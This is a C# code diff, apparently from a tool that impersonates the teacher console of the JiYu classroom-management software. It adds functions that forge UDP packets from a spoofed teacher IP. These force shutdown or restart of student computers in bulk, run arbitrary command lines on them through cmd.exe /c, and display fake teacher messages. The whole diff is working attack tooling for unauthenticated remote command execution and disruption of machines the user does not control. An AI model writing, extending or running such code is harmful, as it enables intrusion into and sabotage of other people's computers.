@@ -233,14 +233,16 @@ public class FakeTeacherServer : IDisposable
     public void SendCommand(string studentIp, uint cmdId, string arg = "", bool force = true)
         => SendRaw(JiYuPacket.BuildAppCmdPacket(cmdId, arg, force), studentIp);
 
-    public void SendRaw(byte[] packet, string studentIp)
+    /// <summary>发送原始 UDP 报文；返回是否已交给套接字（不代表对端执行成功）。</summary>
+    public bool SendRaw(byte[] packet, string studentIp)
     {
         try
         {
             _main.Send(packet, packet.Length, studentIp, ListenPort);
             Log($"[→{studentIp}] {packet.Length}B cmd");
+            return true;
         }
-        catch (Exception ex) { Log($"[→{studentIp}] 发送失败: {ex.Message}"); }
+        catch (Exception ex) { Log($"[→{studentIp}] 发送失败: {ex.Message}"); return false; }
     }
 
     /// <summary>批量发命令（学生列表）。</summary>
@@ -304,9 +306,92 @@ public class FakeTeacherServer : IDisposable
     public void SendDmoc(string studentIp, byte[] dmocPacket)
         => SendRaw(dmocPacket, studentIp);
 
-    public void SendDmocBulk(IEnumerable<string> studentIps, byte[] dmocPacket)
+    public int SendDmocBulk(IEnumerable<string> studentIps, byte[] dmocPacket)
     {
-        foreach (var ip in studentIps) SendRaw(dmocPacket, ip);
+        int sent = 0;
+        foreach (var ip in studentIps) if (SendRaw(dmocPacket, ip)) sent++;
+        return sent;
+    }
+
+    // ---- v3.6.0：假教师端的高层 DMOC 指令 -------------------------------------------------
+    // 与 DademainTools 的参考路径保持一致：这三种能力走 DMOC 直发模板到学生 UDP 4705，
+    // 不使用 COMD 事务封装。学生端实际是否执行还取决于其版本、状态、强制策略与退避节流。
+
+    private string CommandTeacherIp()
+    {
+        var ip = TeacherIp;
+        if (!JiYuTargetList.TryIPv4(ip, out _))
+            throw new FormatException($"伪装教师 IP「{ip}」不是有效的 IPv4 地址，请先在上方填写或嗅探教师机 IP。");
+        return ip;
+    }
+
+    private static List<string> CleanTargets(IEnumerable<string> studentIps)
+        => studentIps.Where(x => !string.IsNullOrWhiteSpace(x)).Select(x => x.Trim()).Distinct(StringComparer.Ordinal).ToList();
+
+    // JiYuPacket 的 UTF-16 字段是定长并保留结尾 NUL；超长会被静默截断，因此假教师入口显式拒绝。
+    private static void RequireUtf16Fits(string value, int fieldBytes, string what)
+    {
+        if (value.IndexOf('\0') >= 0) throw new ArgumentException($"{what}不能包含 NUL 字符");
+        int maxBytes = fieldBytes - 2;
+        if (System.Text.Encoding.Unicode.GetByteCount(value) > maxBytes)
+            throw new ArgumentException($"{what}过长：当前约 {System.Text.Encoding.Unicode.GetByteCount(value) / 2} 字符，此模板最多 {maxBytes / 2} 个 UTF-16 字符（中文与英文均按字符计）");
+    }
+
+    public static byte[] BuildPowerForFakeTeacher(string teacherIp, uint cmdId, uint countdownSeconds = 5, string message = "", bool force = true)
+    {
+        if (cmdId != JiYuPacket.CmdShutdown && cmdId != JiYuPacket.CmdRestart)
+            throw new ArgumentOutOfRangeException(nameof(cmdId), "仅支持关机(0x14)或重启(0x13)");
+        if (!JiYuTargetList.TryIPv4(teacherIp, out _)) throw new FormatException("伪装教师 IP 不是有效的 IPv4 地址");
+        RequireUtf16Fits(message ?? "", 514, "电源提示消息");
+        return JiYuPacket.BuildPower(cmdId, teacherIp, countdownSeconds, message, force);
+    }
+
+    public static byte[] BuildRemoteCommandForFakeTeacher(string teacherIp, string commandLine)
+    {
+        if (string.IsNullOrWhiteSpace(commandLine)) throw new ArgumentException("命令不能为空", nameof(commandLine));
+        if (!JiYuTargetList.TryIPv4(teacherIp, out _)) throw new FormatException("伪装教师 IP 不是有效的 IPv4 地址");
+        var args = "/c " + commandLine;
+        RequireUtf16Fits(args, 320, "远程命令行（含 /c 前缀）");
+        return JiYuPacket.BuildRemoteRun(teacherIp, @"C:\Windows\system32\cmd.exe", args);
+    }
+
+    public static byte[] BuildMessageForFakeTeacher(string teacherIp, string text)
+    {
+        if (string.IsNullOrEmpty(text)) throw new ArgumentException("消息不能为空", nameof(text));
+        if (!JiYuTargetList.TryIPv4(teacherIp, out _)) throw new FormatException("伪装教师 IP 不是有效的 IPv4 地址");
+        RequireUtf16Fits(text, 898, "仿真消息正文");
+        return JiYuPacket.BuildMessage(teacherIp, text);
+    }
+
+    /// <summary>关机/重启：DMOC BuildPower（cmdId 0x14 / 0x13，默认强制、倒计时 5 秒）。</summary>
+    public int SendPowerBulk(IEnumerable<string> studentIps, uint cmdId, uint countdownSeconds = 5, string message = "", bool force = true)
+    {
+        var ips = CleanTargets(studentIps);
+        var pkt = BuildPowerForFakeTeacher(CommandTeacherIp(), cmdId, countdownSeconds, message, force);
+        Log($"[DMOC] 电源命令 cmdId=0x{cmdId:X}{(force ? "|强制" : "")} 倒计时={countdownSeconds}s 报文={pkt.Length}B 目标={ips.Count} 台");
+        return SendDmocBulk(ips, pkt);
+    }
+
+    /// <summary>
+    /// 远程命令：DMOC BuildRemoteRun（cmdId 0x0F，CreateProcess 风格的原生模板）。
+    /// 命令行交给 cmd.exe /c；无回显，同一学生有执行节流（参考 20 秒）。返回成功交出的报文数。
+    /// </summary>
+    public int SendRemoteCommandBulk(IEnumerable<string> studentIps, string commandLine)
+    {
+        var ips = CleanTargets(studentIps);
+        const string cmdExe = @"C:\Windows\system32\cmd.exe";
+        var pkt = BuildRemoteCommandForFakeTeacher(CommandTeacherIp(), commandLine);
+        Log($"[DMOC] 远程命令 cmdId=0x{JiYuPacket.CmdRemoteRun:X} 执行器={cmdExe} /c 报文={pkt.Length}B 目标={ips.Count} 台");
+        return SendDmocBulk(ips, pkt);
+    }
+
+    /// <summary>极域仿真课堂消息（教师消息弹窗）：DMOC BuildMessage（category 0x800，cmdId 0x05）。</summary>
+    public int SendMessageBulk(IEnumerable<string> studentIps, string text)
+    {
+        var ips = CleanTargets(studentIps);
+        var pkt = BuildMessageForFakeTeacher(CommandTeacherIp(), text);
+        Log($"[DMOC] 仿真消息 cmdId=0x{JiYuPacket.CmdRename:X} 文本={text.Length} 字 报文={pkt.Length}B 目标={ips.Count} 台");
+        return SendDmocBulk(ips, pkt);
     }
 
     /// <summary>MCMD 远控事务：通知学生以 mode 模式把输入流转到 (studentIp, highPort)。</summary>
